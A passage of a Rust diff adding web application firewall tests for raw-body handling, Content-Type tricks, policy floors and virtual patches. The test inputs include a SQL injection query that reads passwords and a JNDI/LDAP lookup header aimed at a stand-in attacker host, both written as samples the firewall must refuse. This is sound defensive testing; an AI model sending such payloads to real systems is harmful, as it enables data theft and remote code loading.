+            ("application/octet-stream, application/json", &json[..]),
+            ("image/png; x=urlencoded", ATTACK),
+        ] {
+            let v = judge(&waf, &editor, "/editor/", &[ct(t)], body);
+            assert!(refused(&v), "{t}: {v:?}");
+        }
+        // Two Content-Types: ambiguous, read as before.
+        let v = judge(
+            &waf,
+            &editor,
+            "/editor/",
+            &[ct("image/png"), ct("application/x-www-form-urlencoded")],
+            ATTACK,
+        );
+        assert!(refused(&v), "{v:?}");
+        // The URI and the headers are still inspected.
+        let v = judge(
+            &waf,
+            &editor,
+            "/editor/?q=1%27%20union%20select%20password%20from%20users--",
+            &[ct("image/png")],
+            b"x",
+        );
+        assert!(refused(&v), "{v:?}");
+        let v = judge(
+            &waf,
+            &editor,
+            "/editor/",
+            &[ct("image/png"), ("x-q", "${jndi:ldap://evil.example/a}")],
+            b"x",
+        );
+        assert!(refused(&v), "{v:?}");
+    }
+
+    /// The floor's CRS classes and rules are kept on raw bodies too, unless
+    /// it allows `raw_body`.
+    #[test]
+    fn a_raised_floor_refuses_raw_bodies() {
+        let config = config(false);
+        let route = "[sites.app.routes.\"/editor/\"]\nwaf = { raw_body = true }\n";
+        compile(&config, route).unwrap();
+        for floor in [
+            "[floor]\ncrs_classes = [\"protocol\"]\n",
+            "[floor]\nrules = [\"200002-200016\", \"942100\"]\n",
+            "[floor]\nraw_body = false\n",
+        ] {
+            let policy = format!("{floor}{route}");
+            let err = format!("{:#}", compile(&config, &policy).err().unwrap());
+            assert!(err.contains("raw_body"), "{floor}: {err}");
+            compile(&config, floor).unwrap();
+        }
+        compile(
+            &config,
+            &format!("[floor]\ncrs_classes = [\"protocol\"]\nraw_body = true\n{route}"),
+        )
+        .unwrap();
+    }
+
+    /// A floor that demands blocking keeps `block_at` at `medium` unless it
+    /// allows `high`; where the semantic rules do not block, it says nothing.
+    #[test]
+    fn a_blocking_floor_keeps_block_at_medium() {
+        let config = config(true);
+        let high = "[defaults]\nwaf = { mode = \"block\", semantic = { block_at = \"high\" } }\n";
+        compile(&config, high).unwrap();
+        for floor in [
+            "[floor]\nmode = \"block\"\n",
+            "[floor]\nblock_at = \"medium\"\n",
+        ] {
+            let policy = format!("{floor}{high}");
+            let err = format!("{:#}", compile(&config, &policy).err().unwrap());
+            assert!(err.contains("waf.semantic.block_at"), "{floor}: {err}");
+        }
+        compile(
+            &config,
+            &format!("[floor]\nmode = \"block\"\nblock_at = \"high\"\n{high}"),
+        )
+        .unwrap();
+        compile(
+            &config,
+            "[floor]\nmode = \"block\"\n[defaults]\nwaf = { mode = \"block\", \
+             semantic = { mode = \"detect\", block_at = \"high\" } }\n",
+        )
+        .unwrap();
+    }
+
+    /// A virtual patch's match is in the verdict and so in rule statistics
+    /// (#148), in `block` and in `detect`, whatever it declares.
+    #[test]
+    fn virtual_patch_matches_are_in_verdicts() {
+        use crate::security::patches::{Patch, PatchMode, PatchSet};
+        let config = config(true);
+        let patch = |id: &str, mode, rule: &str| Patch {
+            id: id.into(),
+            description: String::new(),
+            mode,
+            status: 403,
+            when: None,
+            seclang: Some(rule.into()),
+            created: 0,
+            until: None,
+            author: String::new(),
+        };
+        let patches = PatchSet::compile(
+            vec![
+                patch(
+                    "stop",
+                    PatchMode::Block,
+                    r#"SecRule ARGS:x "@streq stopme" "id:9100001,phase:2,deny,status:403""#,
+                ),
+                patch(
+                    "watch",
+                    PatchMode::Detect,
+                    r#"SecRule ARGS:x "@streq watchme" "id:9100002,phase:2,deny,status:403""#,
+                ),
+            ],
+            &config,
+            1,
+        )
+        .unwrap();
+        let policy = compile(&config, "[defaults]\nwaf = { mode = \"block\" }\n").unwrap();
+        let text = render(&policy, &patches.seclang).unwrap();
+        let waf = Waf::load(config.waf.as_ref().unwrap(), 1 << 20, &text).unwrap();
+        let app = scope("app", None);
+        let get = |uri: &str| verdict(&waf, Some(&app), "GET", uri, None, b"");
+        let has = |v: &Verdict, id: &str| v.rules.iter().any(|r| r == id);
+
+        let v = get("/?x=stopme").unwrap();
+        assert!(!v.detect_only && has(&v, "9100001"), "{v:?}");
+        let v = get("/?x=watchme").unwrap();
+        assert!(v.detect_only && has(&v, "9100002"), "{v:?}");
+        let v = get("/?x=watchme&q=1%27%20UNION%20SELECT%20password%20FROM%20users--").unwrap();
+        assert!(!v.detect_only && has(&v, "9100002"), "{v:?}");
+        assert_eq!(get("/?x=other"), None);
+    }
+
     #[test]
     fn invalid_settings_are_refused() {
         let config = config(false);
@@ -1389,6 +2211,23 @@ mod tests {
         ] {
             let policy = compile(&config, policy).unwrap();
             let err = format!("{:#}", generate(&policy.waf).unwrap_err());
+            assert!(err.contains(needle), "{err}");
+        }
+        for (policy, needle) in [
+            (
+                "[sites.app]\nwaf = { uploads = { extensions = [\".jpg\"] } }",
+                "not an extension",
+            ),
+            (
+                "[sites.app]\nwaf = { uploads = { extensions = [\"a|b\"] } }",
+                "not an extension",
+            ),
+            (
+                "[sites.app]\nwaf = { uploads = { mode = \"block\" } }",
+                "needs extensions",
+            ),
+        ] {
+            let err = format!("{:#}", compile(&config, policy).err().unwrap());
             assert!(err.contains(needle), "{err}");
         }
     }
